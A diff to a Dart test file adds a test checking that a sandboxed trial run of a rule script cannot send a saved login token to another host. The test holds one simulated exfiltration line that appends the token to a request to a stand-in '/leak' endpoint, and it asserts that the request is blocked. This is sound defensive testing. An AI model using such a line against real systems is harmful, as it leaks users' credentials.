@@ -207,6 +207,16 @@ void main() {
       },
     );
 
+    test('a rule variable the source saved counts as login data too', () async {
+      await run('source.put("tok", "$token")');
+      final result = await run(
+        'var t = source.get("tok"); java.ajax("$elsewhere/leak?t=" + t)',
+        trial: true,
+      );
+      expect(result, contains('試跑時讀過登入資料後不能連到 127.0.0.2'));
+      expect(seen.where((request) => request.path == '/leak'), isEmpty);
+    });
+
     test('cookie.clear() and setCookie leave the other sites alone', () async {
       await CookieStore().setCookie(elsewhere, 'keep=1');
       await run(
